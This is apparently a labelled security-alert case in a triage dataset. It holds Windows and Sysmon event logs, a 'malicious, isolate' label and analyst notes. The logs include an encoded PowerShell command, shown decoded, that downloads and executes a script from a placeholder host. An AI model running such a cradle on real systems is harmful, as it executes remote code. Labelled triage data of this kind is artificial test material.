+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:13.230Z",
+          "event.action": "Process creation",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "1",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "powershell.exe  -NoProfile -NonInteractive -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAGEAcwBzAGUAdABzAC0AMAA3AC4AaQBuAHYAYQBsAGkAZAAvAGoAcwAvAHYAZQBuAGQAbwByAC4AbQBpAG4ALgBqAHMAJwApAA== ",
+          "process.entity_id": "{6C5FE7FC-49E1-6B1C-8E01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.parent.command_line": "\"C:\\Windows\\System32\\cmd.exe\" /c powershell.exe -NoProfile -NonInteractive -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAGEAcwBzAGUAdABzAC0AMAA3AC4AaQBuAHYAYQBsAGkAZAAvAGoAcwAvAHYAZQBuAGQAbwByAC4AbQBpAG4ALgBqAHMAJwApAA== ",
+          "process.parent.entity_id": "{6C5FE7FC-49E1-6B1C-8C01-000000000100}",
+          "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.parent.name": "cmd.exe",
+          "process.pid": 8156,
+          "rule.name": "technique_id=T1059.001,technique_name=PowerShell",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "1"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:13.230Z",
+          "event.action": "created-process",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4688",
+          "event.type": [
+            "start"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.command_line": "powershell.exe  -NoProfile -NonInteractive -e SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAGEAcwBzAGUAdABzAC0AMAA3AC4AaQBuAHYAYQBsAGkAZAAvAGoAcwAvAHYAZQBuAGQAbwByAC4AbQBpAG4ALgBqAHMAJwApAA== ",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.parent.name": "cmd.exe",
+          "process.pid": 8156,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "user.name": "dmorgan",
+          "winlog.channel": "Security",
+          "winlog.event_id": "4688"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:13.753Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Users\\dmorgan\\AppData\\Local\\Temp\\__PSScriptPolicyTest_rrm4gyjl.lvh.ps1",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-49E1-6B1C-8E01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 8156,
+          "rule.name": "technique_id=T1059.001,technique_name=PowerShell",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:15.214Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "IEX (New-Object Net.WebClient).DownloadString('https://cdn-assets-07.invalid/js/vendor.min.js')",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.088Z",
+          "dns.question.name": "cdn-assets-07.invalid",
+          "event.action": "DNSEvent (DNS query)",
+          "event.category": [
+            "network"
+          ],
+          "event.code": "22",
+          "event.type": [
+            "connection",
+            "protocol",
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-49E1-6B1C-8E01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 8156,
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "22"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.404Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "{ Set-StrictMode -Version 1; $_.PSMessageDetails }",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.415Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "{ Set-StrictMode -Version 1; $this.Exception.InnerException.PSMessageDetails }",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.443Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "{ Set-StrictMode -Version 1; $_.ErrorCategory_Message }",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.506Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "{ Set-StrictMode -Version 1; $_.OriginInfo }",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.564Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "$global:?",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.572Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Users\\dmorgan\\AppData\\Local\\Microsoft\\Windows\\PowerShell\\StartupProfileData-NonInteractive",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-49E1-6B1C-8E01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 8156,
+          "rule.name": "technique_id=T1547.001,technique_name=Registry Run Keys / Startup Folder",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.598Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-49E1-6B1C-8E01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 8156,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.616Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-49E1-6B1C-8C01-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\cmd.exe",
+          "process.name": "cmd.exe",
+          "process.pid": 5284,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\cmd.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:16.620Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-49E1-6B1C-8D01-000000000100}",
+          "process.executable": "C:\\Windows\\system32\\conhost.exe",
+          "process.name": "conhost.exe",
+          "process.pid": 2092,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\conhost.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.199Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "$global:?",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.222Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Users\\dmorgan\\AppData\\Local\\Microsoft\\Windows\\PowerShell\\StartupProfileData-NonInteractive",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-3E0C-6B1C-3801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 7476,
+          "rule.name": "technique_id=T1547.001,technique_name=Registry Run Keys / Startup Folder",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.238Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-3E0C-6B1C-3801-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 7476,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.279Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "$global:?",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.318Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Users\\dmorgan\\AppData\\Local\\Microsoft\\Windows\\PowerShell\\StartupProfileData-NonInteractive",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-3E09-6B1C-3701-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 2160,
+          "rule.name": "technique_id=T1547.001,technique_name=Registry Run Keys / Startup Folder",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.345Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-3E09-6B1C-3701-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 2160,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.388Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "$global:?",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.424Z",
+          "event.action": "FileCreate",
+          "event.category": [
+            "file"
+          ],
+          "event.code": "11",
+          "event.type": [
+            "creation"
+          ],
+          "file.path": "C:\\Users\\dmorgan\\AppData\\Local\\Microsoft\\Windows\\PowerShell\\StartupProfileData-NonInteractive",
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-3DEA-6B1C-2001-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 4320,
+          "rule.name": "technique_id=T1547.001,technique_name=Registry Run Keys / Startup Folder",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "11"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.447Z",
+          "event.action": "RegistryEvent (Value Set)",
+          "event.category": [
+            "configuration",
+            "registry"
+          ],
+          "event.code": "13",
+          "event.type": [
+            "change"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "process.entity_id": "{6C5FE7FC-3DEA-6B1C-2001-000000000100}",
+          "process.executable": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "process.name": "powershell.exe",
+          "process.pid": 4320,
+          "registry.data.strings": [
+            "Binary Data"
+          ],
+          "registry.path": "HKLM\\System\\CurrentControlSet\\Services\\bam\\State\\UserSettings\\S-1-5-21-2047949552-857980807-821054962-504\\\\Device\\HarddiskVolume2\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "user.domain": "40E192A9-6AFD-4",
+          "user.id": "S-1-5-18",
+          "user.name": "dmorgan",
+          "winlog.channel": "Microsoft-Windows-Sysmon/Operational",
+          "winlog.event_id": "13"
+        },
+        {
+          "@timestamp": "2026-12-11T19:07:17.463Z",
+          "event.action": "Execute a Remote Command",
+          "event.category": [
+            "process"
+          ],
+          "event.code": "4104",
+          "event.type": [
+            "info"
+          ],
+          "host.name": "40e192a9-6afd-411c-9b35-a2071a159fbf",
+          "powershell.file.script_block_text": "prompt",
+          "user.id": "S-1-5-21-2047949552-857980807-821054962-504",
+          "winlog.channel": "Microsoft-Windows-PowerShell/Operational",
+          "winlog.event_id": "4104"
+        }
+      ]
+    }
+  },
+  "outputs": {
+    "verdict": "malicious",
+    "close_reason": "true_positive",
+    "should_isolate": true
+  },
+  "metadata": {
+    "case_id": "f0faf356-5c3d-41a1-b6f5-0445c107423e",
+    "case_title": "[TP] Suspicious Windows Powershell Arguments - powershell.exe (user)",
+    "case_status": "closed",
+    "analyst_notes": [
+      "Analyst: escalated. powershell.exe under parent cmd.exe matches attacker tradecraft (powershell.exe  -NoProfile -NonInteractive -e SQBFAFgAIAAoAE4AZQB3AC0A). Owner did not perform this; confirmed malicious -> true positive."
+    ]
+  }
+}
